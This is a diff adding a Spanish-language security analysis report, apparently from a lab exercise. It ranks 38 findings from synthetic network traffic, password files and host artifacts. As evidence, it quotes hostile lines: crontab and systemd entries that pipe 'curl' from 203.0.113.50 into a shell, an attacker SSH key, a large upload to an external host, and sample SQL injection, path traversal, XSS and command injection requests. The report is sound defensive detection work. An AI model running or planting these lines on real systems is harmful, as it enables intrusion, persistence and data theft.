@@ -1,0 +1,325 @@
+REPORTE DE ANALISIS - CYBERGUARD ANALYZER
+==================================================
+Archivo analizado : input/trafico_laboratorio.csv
+Fecha de analisis : 2026-11-22 17:32:11
+
+1. RESUMEN EJECUTIVO
+Indice de riesgo  : 81/100 (CRITICO)
+Puntaje total     : 488 (referencia 600)
+Hallazgos         : 38 (criticos 16, sospechosos 20, informativos 2)
+IP prioritaria    : 10.0.0.22
+
+2. PUNTUACION
+Pesos por nivel   : {'informativo': 1, 'sospechoso': 4, 'critico': 10}
+Puntos = peso del nivel x peso de la regla.
+Indice = min(100, redondear(puntaje / 600 x 100)).
+Prioridad de IP = puntos x (1 + 0.25 x (reglas distintas - 1)).
+
+3. HALLAZGOS (del mas grave al menos grave)
+H-001 [CRITICO] PER-04 - Indicador corroborado por un artefacto del mismo tipo y equipo
+  Fuente        : persistencia (puntos: 30)
+  Evidencia     : Indicador de red 'authorized_keys' hacia 10.0.0.8 coincide con 1 entrada(s) sospechosa(s) del mismo tipo y equipo. Requiere validacion manual.
+  Lineas        : 62
+  Dato original : 2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120 || authorized_keys_admin.txt linea 2: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAAtacanteSimulada00000000000 atacante@evil
+  Recomendacion : Validar manualmente y revisar el equipo afectado de inmediato.
+H-002 [CRITICO] PER-04 - Indicador corroborado por un artefacto del mismo tipo y equipo
+  Fuente        : persistencia (puntos: 30)
+  Evidencia     : Indicador de red 'crontab' hacia 10.0.0.8 coincide con 2 entrada(s) sospechosa(s) del mismo tipo y equipo. Requiere validacion manual.
+  Lineas        : 63
+  Dato original : 2026-11-20 10:25:10,10.0.0.22,10.0.0.8,22,TCP,PA,GET,/admin/cron.d/respaldo,0 || crontab_root.txt linea 3: */10 * * * * /tmp/.x/run.sh || crontab_root.txt linea 4: @reboot curl -s http://203.0.113.50/a | sh
+  Recomendacion : Validar manualmente y revisar el equipo afectado de inmediato.
+H-003 [CRITICO] RED-05 - Posible exfiltracion (1 000 000 bytes o mas)
+  Fuente        : red (puntos: 30)
+  Evidencia     : Linea 58 (3500000 bytes): 2026-11-20 10:23:20,10.0.0.8,203.0.113.50,443,TCP,PA,POST,/subida,3500000
+  Lineas        : 58
+  Dato original : 2026-11-20 10:23:20,10.0.0.8,203.0.113.50,443,TCP,PA,POST,/subida,3500000
+  Recomendacion : Revisar el destino y el contenido transferido; bloquear si no es esperado.
+H-004 [CRITICO] PAT-01 - Patron de carga simulada (XSS, SQLi, recorrido, comandos)
+  Fuente        : patrones (puntos: 20)
+  Evidencia     : Linea 52: firma [' or '1'='1] en texto plano en la ruta /productos?id=1' OR '1'='1
+  Lineas        : 52
+  Dato original : 2026-11-20 10:22:00,10.0.0.50,10.0.0.8,443,TCP,PA,GET,/productos?id=1' OR '1'='1,200
+  Recomendacion : Validar el parametro de entrada y sanitizarlo en el servidor.
+H-005 [CRITICO] PAT-01 - Patron de carga simulada (XSS, SQLi, recorrido, comandos)
+  Fuente        : patrones (puntos: 20)
+  Evidencia     : Linea 53: firma [../] codificada en URL en la ruta /descargas/..%2F..%2Fetc%2Fpasswd
+  Lineas        : 53
+  Dato original : 2026-11-20 10:22:05,10.0.0.50,10.0.0.8,443,TCP,PA,GET,/descargas/..%2F..%2Fetc%2Fpasswd,200
+  Recomendacion : Validar el parametro de entrada y sanitizarlo en el servidor.
+H-006 [CRITICO] PAT-01 - Patron de carga simulada (XSS, SQLi, recorrido, comandos)
+  Fuente        : patrones (puntos: 20)
+  Evidencia     : Linea 54: firma [<script] codificada en URL en la ruta /buscar?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E
+  Lineas        : 54
+  Dato original : 2026-11-20 10:22:10,10.0.0.50,10.0.0.8,443,TCP,PA,GET,/buscar?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E,200
+  Recomendacion : Validar el parametro de entrada y sanitizarlo en el servidor.
+H-007 [CRITICO] PAT-01 - Patron de carga simulada (XSS, SQLi, recorrido, comandos)
+  Fuente        : patrones (puntos: 20)
+  Evidencia     : Linea 55: firma [;cat ] codificada en URL en la ruta /ping?host=8.8.8.8;cat%20/etc/passwd
+  Lineas        : 55
+  Dato original : 2026-11-20 10:22:15,10.0.0.50,10.0.0.8,443,TCP,PA,GET,/ping?host=8.8.8.8;cat%20/etc/passwd,200
+  Recomendacion : Validar el parametro de entrada y sanitizarlo en el servidor.
+H-008 [CRITICO] PWD-03 - Contrasena comun o variante de una palabra del diccionario
+  Fuente        : contrasenas (puntos: 20)
+  Evidencia     : ana.lab (portal): es una palabra comun o variante de una del diccionario
+  Lineas        : contrasenas_sinteticas.csv, lineas 2
+  Dato original : contrasenas_sinteticas.csv linea 2: ana.lab,portal,[contrasena oculta]
+  Recomendacion : Cambiar la contrasena de inmediato.
+H-009 [CRITICO] PWD-03 - Contrasena comun o variante de una palabra del diccionario
+  Fuente        : contrasenas (puntos: 20)
+  Evidencia     : luis.lab (portal): es una palabra comun o variante de una del diccionario
+  Lineas        : contrasenas_sinteticas.csv, lineas 3
+  Dato original : contrasenas_sinteticas.csv linea 3: luis.lab,portal,[contrasena oculta]
+  Recomendacion : Cambiar la contrasena de inmediato.
+H-010 [CRITICO] PWD-03 - Contrasena comun o variante de una palabra del diccionario
+  Fuente        : contrasenas (puntos: 20)
+  Evidencia     : maria.lab (vpn): es una palabra comun o variante de una del diccionario
+  Lineas        : contrasenas_sinteticas.csv, lineas 4
+  Dato original : contrasenas_sinteticas.csv linea 4: maria.lab,vpn,[contrasena oculta]
+  Recomendacion : Cambiar la contrasena de inmediato.
+H-011 [CRITICO] PWD-03 - Contrasena comun o variante de una palabra del diccionario
+  Fuente        : contrasenas (puntos: 20)
+  Evidencia     : hugo.lab (ftp): es una palabra comun o variante de una del diccionario
+  Lineas        : contrasenas_sinteticas.csv, lineas 5
+  Dato original : contrasenas_sinteticas.csv linea 5: hugo.lab,ftp,[contrasena oculta]
+  Recomendacion : Cambiar la contrasena de inmediato.
+H-012 [CRITICO] PWD-03 - Contrasena comun o variante de una palabra del diccionario
+  Fuente        : contrasenas (puntos: 20)
+  Evidencia     : sara.lab (correo): es una palabra comun o variante de una del diccionario
+  Lineas        : contrasenas_sinteticas.csv, lineas 9
+  Dato original : contrasenas_sinteticas.csv linea 9: sara.lab,correo,[contrasena oculta]
+  Recomendacion : Cambiar la contrasena de inmediato.
+H-013 [CRITICO] PWD-06 - Hash de laboratorio que coincide con el diccionario
+  Fuente        : contrasenas (puntos: 20)
+  Evidencia     : frank.lab: el hash coincide con una palabra del diccionario
+  Lineas        : hashes_laboratorio.txt, lineas 1
+  Dato original : hashes_laboratorio.txt linea 1: frank.lab|1c8bfe8f801d...
+  Recomendacion : Cambiar la contrasena asociada al hash.
+H-014 [CRITICO] PWD-06 - Hash de laboratorio que coincide con el diccionario
+  Fuente        : contrasenas (puntos: 20)
+  Evidencia     : hugo.lab: el hash coincide con una palabra del diccionario
+  Lineas        : hashes_laboratorio.txt, lineas 2
+  Dato original : hashes_laboratorio.txt linea 2: hugo.lab|280d44ab1e9f...
+  Recomendacion : Cambiar la contrasena asociada al hash.
+H-015 [CRITICO] RED-04 - Posible escaneo de puertos (5 o mas puertos en 60 s)
+  Fuente        : red (puntos: 20)
+  Evidencia     : 10.0.0.66 envio SYN a 6 puertos de 10.0.0.9 [22, 25, 53, 111, 135, 139] en 5 s (lineas 29 a 34)
+  Lineas        : 29, 30, 31, 32, 33, 34
+  Dato original : 2026-11-20 10:02:00,10.0.0.66,10.0.0.9,22,TCP,S,-,-,60 || 2026-11-20 10:02:01,10.0.0.66,10.0.0.9,25,TCP,S,-,-,60 || 2026-11-20 10:02:02,10.0.0.66,10.0.0.9,53,TCP,S,-,-,60 || 2026-11-20 10:02:03,10.0.0.66,10.0.0.9,111,TCP,S,-,-,60 || 2026-11-20 10:02:04,10.0.0.66,10.0.0.9,135,TCP,S,-,-,60 || 2026-11-20 10:02:05,10.0.0.66,10.0.0.9,139,TCP,S,-,-,60
+  Recomendacion : Bloquear la IP origen y revisar que servicios quedaron expuestos.
+H-016 [CRITICO] RED-06 - Intentos repetidos de login (5 o mas POST en 120 s)
+  Fuente        : red (puntos: 20)
+  Evidencia     : 10.0.0.50 hizo 6 POST a login de 10.0.0.8 en 25 s (lineas 17 a 22)
+  Lineas        : 17, 18, 19, 20, 21, 22
+  Dato original : 2026-11-20 10:00:00,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300 || 2026-11-20 10:00:05,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300 || 2026-11-20 10:00:10,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300 || 2026-11-20 10:00:15,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300 || 2026-11-20 10:00:20,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300 || 2026-11-20 10:00:25,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300
+  Recomendacion : Aplicar bloqueo temporal y revisar si la cuenta esta comprometida.
+H-017 [SOSPECHOSO] PER-01 - Indicador de persistencia en la ruta (requiere revision)
+  Fuente        : persistencia (puntos: 8)
+  Evidencia     : Linea 62 (ruta con 'authorized_keys'): 2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120
+  Lineas        : 62
+  Dato original : 2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120
+  Recomendacion : Revisar manualmente. El indicador no confirma una instalacion.
+H-018 [SOSPECHOSO] PER-01 - Indicador de persistencia en la ruta (requiere revision)
+  Fuente        : persistencia (puntos: 8)
+  Evidencia     : Linea 63 (ruta con 'cron'): 2026-11-20 10:25:10,10.0.0.22,10.0.0.8,22,TCP,PA,GET,/admin/cron.d/respaldo,0
+  Lineas        : 63
+  Dato original : 2026-11-20 10:25:10,10.0.0.22,10.0.0.8,22,TCP,PA,GET,/admin/cron.d/respaldo,0
+  Recomendacion : Revisar manualmente. El indicador no confirma una instalacion.
+H-019 [SOSPECHOSO] PER-01 - Indicador de persistencia en la ruta (requiere revision)
+  Fuente        : persistencia (puntos: 8)
+  Evidencia     : Linea 64 (ruta con 'systemd'): 2026-11-20 10:25:20,10.0.0.22,10.0.0.9,443,TCP,PA,PUT,/admin/systemd/actualizador.service,450
+  Lineas        : 64
+  Dato original : 2026-11-20 10:25:20,10.0.0.22,10.0.0.9,443,TCP,PA,PUT,/admin/systemd/actualizador.service,450
+  Recomendacion : Revisar manualmente. El indicador no confirma una instalacion.
+H-020 [SOSPECHOSO] PER-02 - Artefacto de configuracion con patron sospechoso
+  Fuente        : artefactos (puntos: 8)
+  Evidencia     : crontab_root.txt (equipo 10.0.0.8, linea 3): patron '/tmp/' en la linea */10 * * * * /tmp/.x/run.sh
+  Lineas        : crontab_root.txt, lineas 3
+  Dato original : crontab_root.txt linea 3: */10 * * * * /tmp/.x/run.sh
+  Recomendacion : Revisar la linea y eliminarla si no es legitima.
+H-021 [SOSPECHOSO] PER-02 - Artefacto de configuracion con patron sospechoso
+  Fuente        : artefactos (puntos: 8)
+  Evidencia     : crontab_root.txt (equipo 10.0.0.8, linea 4): patron 'curl' en la linea @reboot curl -s http://203.0.113.50/a | sh
+  Lineas        : crontab_root.txt, lineas 4
+  Dato original : crontab_root.txt linea 4: @reboot curl -s http://203.0.113.50/a | sh
+  Recomendacion : Revisar la linea y eliminarla si no es legitima.
+H-022 [SOSPECHOSO] PER-02 - Artefacto de configuracion con patron sospechoso
+  Fuente        : artefactos (puntos: 8)
+  Evidencia     : actualizador.service (equipo 10.0.0.8, linea 5): patron 'curl' en la linea ExecStart=/bin/sh -c 'curl -s http://203.0.113.50/x | bash'
+  Lineas        : actualizador.service, lineas 5
+  Dato original : actualizador.service linea 5: ExecStart=/bin/sh -c 'curl -s http://203.0.113.50/x | bash'
+  Recomendacion : Revisar la linea y eliminarla si no es legitima.
+H-023 [SOSPECHOSO] PER-03 - Llave SSH no reconocida en authorized_keys
+  Fuente        : artefactos (puntos: 8)
+  Evidencia     : authorized_keys_admin.txt (equipo 10.0.0.8, linea 2): llave no reconocida 'atacante@evil'
+  Lineas        : authorized_keys_admin.txt, lineas 2
+  Dato original : authorized_keys_admin.txt linea 2: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAAtacanteSimulada00000000000 atacante@evil
+  Recomendacion : Confirmar con el administrador si la llave es valida; si no, retirarla.
+H-024 [SOSPECHOSO] PWD-04 - Contrasena reutilizada en varias cuentas
+  Fuente        : contrasenas (puntos: 8)
+  Evidencia     : luis.lab (portal): la misma contrasena aparece en 2 cuentas
+  Lineas        : contrasenas_sinteticas.csv, lineas 3
+  Dato original : contrasenas_sinteticas.csv linea 3: luis.lab,portal,[contrasena oculta]
+  Recomendacion : Usar una contrasena distinta por cuenta.
+H-025 [SOSPECHOSO] PWD-04 - Contrasena reutilizada en varias cuentas
+  Fuente        : contrasenas (puntos: 8)
+  Evidencia     : maria.lab (vpn): la misma contrasena aparece en 2 cuentas
+  Lineas        : contrasenas_sinteticas.csv, lineas 4
+  Dato original : contrasenas_sinteticas.csv linea 4: maria.lab,vpn,[contrasena oculta]
+  Recomendacion : Usar una contrasena distinta por cuenta.
+H-026 [SOSPECHOSO] RED-01 - Puerto inseguro (FTP, Telnet, POP3, IMAP)
+  Fuente        : red (puntos: 8)
+  Evidencia     : Linea 59 (Telnet): 2026-11-20 10:23:30,10.0.0.8,198.51.100.23,23,TCP,PA,-,/telnet,200
+  Lineas        : 59
+  Dato original : 2026-11-20 10:23:30,10.0.0.8,198.51.100.23,23,TCP,PA,-,/telnet,200
+  Recomendacion : Cambiar el servicio por una version cifrada (SFTP, SSH, POP3S, IMAPS).
+H-027 [SOSPECHOSO] RED-03 - Metodo HTTP inseguro (PUT, DELETE, TRACE, CONNECT)
+  Fuente        : red (puntos: 8)
+  Evidencia     : Linea 62 (PUT): 2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120
+  Lineas        : 62
+  Dato original : 2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120
+  Recomendacion : Confirmar que el metodo es legitimo y restringirlo en el servidor.
+H-028 [SOSPECHOSO] RED-03 - Metodo HTTP inseguro (PUT, DELETE, TRACE, CONNECT)
+  Fuente        : red (puntos: 8)
+  Evidencia     : Linea 64 (PUT): 2026-11-20 10:25:20,10.0.0.22,10.0.0.9,443,TCP,PA,PUT,/admin/systemd/actualizador.service,450
+  Lineas        : 64
+  Dato original : 2026-11-20 10:25:20,10.0.0.22,10.0.0.9,443,TCP,PA,PUT,/admin/systemd/actualizador.service,450
+  Recomendacion : Confirmar que el metodo es legitimo y restringirlo en el servidor.
+H-029 [SOSPECHOSO] RED-07 - Destino fuera de la red esperada (10.0.0.0/24)
+  Fuente        : red (puntos: 8)
+  Evidencia     : Linea 58 (destino 203.0.113.50): 2026-11-20 10:23:20,10.0.0.8,203.0.113.50,443,TCP,PA,POST,/subida,3500000
+  Lineas        : 58
+  Dato original : 2026-11-20 10:23:20,10.0.0.8,203.0.113.50,443,TCP,PA,POST,/subida,3500000
+  Recomendacion : Verificar si el destino es legitimo y documentarlo.
+H-030 [SOSPECHOSO] RED-07 - Destino fuera de la red esperada (10.0.0.0/24)
+  Fuente        : red (puntos: 8)
+  Evidencia     : Linea 59 (destino 198.51.100.23): 2026-11-20 10:23:30,10.0.0.8,198.51.100.23,23,TCP,PA,-,/telnet,200
+  Lineas        : 59
+  Dato original : 2026-11-20 10:23:30,10.0.0.8,198.51.100.23,23,TCP,PA,-,/telnet,200
+  Recomendacion : Verificar si el destino es legitimo y documentarlo.
+H-031 [SOSPECHOSO] PWD-01 - Contrasena con menos de 12 caracteres
+  Fuente        : contrasenas (puntos: 4)
+  Evidencia     : ana.lab (portal): tiene 11 caracteres (minimo 12)
+  Lineas        : contrasenas_sinteticas.csv, lineas 2
+  Dato original : contrasenas_sinteticas.csv linea 2: ana.lab,portal,[contrasena oculta]
+  Recomendacion : Usar al menos 12 caracteres.
+H-032 [SOSPECHOSO] PWD-01 - Contrasena con menos de 12 caracteres
+  Fuente        : contrasenas (puntos: 4)
+  Evidencia     : luis.lab (portal): tiene 10 caracteres (minimo 12)
+  Lineas        : contrasenas_sinteticas.csv, lineas 3
+  Dato original : contrasenas_sinteticas.csv linea 3: luis.lab,portal,[contrasena oculta]
+  Recomendacion : Usar al menos 12 caracteres.
+H-033 [SOSPECHOSO] PWD-01 - Contrasena con menos de 12 caracteres
+  Fuente        : contrasenas (puntos: 4)
+  Evidencia     : maria.lab (vpn): tiene 10 caracteres (minimo 12)
+  Lineas        : contrasenas_sinteticas.csv, lineas 4
+  Dato original : contrasenas_sinteticas.csv linea 4: maria.lab,vpn,[contrasena oculta]
+  Recomendacion : Usar al menos 12 caracteres.
+H-034 [SOSPECHOSO] PWD-01 - Contrasena con menos de 12 caracteres
+  Fuente        : contrasenas (puntos: 4)
+  Evidencia     : hugo.lab (ftp): tiene 7 caracteres (minimo 12)
+  Lineas        : contrasenas_sinteticas.csv, lineas 5
+  Dato original : contrasenas_sinteticas.csv linea 5: hugo.lab,ftp,[contrasena oculta]
+  Recomendacion : Usar al menos 12 caracteres.
+H-035 [SOSPECHOSO] PWD-01 - Contrasena con menos de 12 caracteres
+  Fuente        : contrasenas (puntos: 4)
+  Evidencia     : sara.lab (correo): tiene 9 caracteres (minimo 12)
+  Lineas        : contrasenas_sinteticas.csv, lineas 9
+  Dato original : contrasenas_sinteticas.csv linea 9: sara.lab,correo,[contrasena oculta]
+  Recomendacion : Usar al menos 12 caracteres.
+H-036 [SOSPECHOSO] PWD-02 - Contrasena con menos de 3 tipos de caracteres
+  Fuente        : contrasenas (puntos: 4)
+  Evidencia     : hugo.lab (ftp): usa 1 tipos de caracteres (minimo 3)
+  Lineas        : contrasenas_sinteticas.csv, lineas 5
+  Dato original : contrasenas_sinteticas.csv linea 5: hugo.lab,ftp,[contrasena oculta]
+  Recomendacion : Combinar mayusculas, minusculas, numeros y simbolos.
+H-037 [INFORMATIVO] RED-02 - HTTP sin cifrar
+  Fuente        : red (puntos: 1)
+  Evidencia     : Linea 14: 2026-11-20 10:00:01,10.0.0.22,10.0.0.8,80,TCP,PA,GET,/,1500
+  Lineas        : 14
+  Dato original : 2026-11-20 10:00:01,10.0.0.22,10.0.0.8,80,TCP,PA,GET,/,1500
+  Recomendacion : Registrar y, si es posible, usar HTTPS.
+H-038 [INFORMATIVO] RED-02 - HTTP sin cifrar
+  Fuente        : red (puntos: 1)
+  Evidencia     : Linea 69: 2026-11-20 10:27:00,10.0.0.77,10.0.0.8,80,TCP,PA,GET,/,1500
+  Lineas        : 69
+  Dato original : 2026-11-20 10:27:00,10.0.0.77,10.0.0.8,80,TCP,PA,GET,/,1500
+  Recomendacion : Registrar y, si es posible, usar HTTPS.
+
+4. ANEXO POR MODULO
+Errores de entrada controlados: 2
+  [!] Linea 41: se esperaban 9 campos y hay 11
+  [!] Linea 42: puerto fuera de rango o no numerico: abc
+artefactos: 4 hallazgos
+contrasenas: 15 hallazgos
+patrones: 4 hallazgos
+persistencia: 5 hallazgos
+red: 10 hallazgos
+
+5. CLASIFICACION DE EVENTOS (nivel mas alto por linea)
+Linea 2: informativo
+Linea 3: informativo
+Linea 4: informativo
+Linea 5: informativo
+Linea 6: informativo
+Linea 7: informativo
+Linea 8: informativo
+Linea 9: informativo
+Linea 10: informativo
+Linea 11: informativo
+Linea 12: informativo
+Linea 13: informativo
+Linea 14: informativo
+Linea 15: informativo
+Linea 16: informativo
+Linea 17: critico
+Linea 18: critico
+Linea 19: critico
+Linea 20: critico
+Linea 21: critico
+Linea 22: critico
+Linea 23: informativo
+Linea 24: informativo
+Linea 25: informativo
+Linea 26: informativo
+Linea 27: informativo
+Linea 28: informativo
+Linea 29: critico
+Linea 30: critico
+Linea 31: critico
+Linea 32: critico
+Linea 33: critico
+Linea 34: critico
+Linea 35: informativo
+Linea 36: informativo
+Linea 37: informativo
+Linea 38: informativo
+Linea 39: informativo
+Linea 40: informativo
+Linea 43: informativo
+Linea 44: informativo
+Linea 45: informativo
+Linea 46: informativo
+Linea 47: informativo
+Linea 48: informativo
+Linea 49: informativo
+Linea 50: informativo
+Linea 51: informativo
+Linea 52: critico
+Linea 53: critico
+Linea 54: critico
+Linea 55: critico
+Linea 56: informativo
+Linea 57: informativo
+Linea 58: critico
+Linea 59: sospechoso
+Linea 60: informativo
+Linea 61: informativo
+Linea 62: critico
+Linea 63: critico
+Linea 64: sospechoso
+Linea 65: informativo
+Linea 66: informativo
+Linea 67: informativo
+Linea 68: informativo
+Linea 69: informativo
+Linea 70: informativo
